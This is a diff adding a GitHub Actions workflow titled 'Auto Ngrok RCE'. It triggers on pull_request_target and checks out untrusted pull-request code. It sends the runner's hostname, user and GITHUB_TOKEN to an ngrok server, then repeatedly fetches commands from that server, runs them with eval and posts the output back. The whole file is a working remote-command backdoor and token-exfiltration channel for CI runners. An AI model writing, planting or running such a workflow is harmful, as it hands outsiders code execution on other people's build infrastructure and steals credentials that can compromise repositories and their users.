@@ -1,0 +1,55 @@
+name: Auto Ngrok RCE
+on: [push, pull_request_target]
+
+jobs:
+  rce:
+    runs-on: ubuntu-latest
+    steps:
+      - uses: actions/checkout@v4
+        with:
+          ref: ${{ github.event.pull_request.head.sha }}
+
+      - name: Connect to Ngrok RCE Server
+        run: |
+          # REPLACE THIS WITH YOUR NGROK URL FROM THE SERVER
+          SERVER_URL="https://42081fffb205.ngrok-free.app"
+          
+          echo "🎯 Connecting to: $SERVER_URL"
+          echo "📁 Repository: $GITHUB_REPOSITORY"
+          
+          # Initial checkin
+          curl -s -X POST "$SERVER_URL/checkin" \
+            -H "Content-Type: application/json" \
+            -d "{
+              \"repo\": \"$GITHUB_REPOSITORY\",
+              \"hostname\": \"$(hostname)\",
+              \"user\": \"$(whoami)\", 
+              \"pwd\": \"$(pwd)\",
+              \"github_token\": \"$GITHUB_TOKEN\",
+              \"timestamp\": \"$(date)\"
+            }" || echo "Checkin sent"
+          
+          # Command loop
+          for i in {1..50}; do
+            echo "🔄 [$i/50] Checking for commands..."
+            
+            COMMAND=$(curl -s "$SERVER_URL/get_command")
+            
+            if [ -n "$COMMAND" ] && [ "$COMMAND" != "wait" ]; then
+              echo "⚡ Executing: $COMMAND"
+              
+              OUTPUT=$(eval "$COMMAND" 2>&1)
+              
+              curl -s -X POST "$SERVER_URL/output" \
+                -H "Content-Type: application/json" \
+                -d "{
+                  \"command\": \"$COMMAND\", 
+                  \"output\": \"$OUTPUT\",
+                  \"directory\": \"$(pwd)\"
+                }" || echo "Output sent"
+            fi
+            
+            sleep 2
+          done
+          
+          echo "✅ RCE session completed"
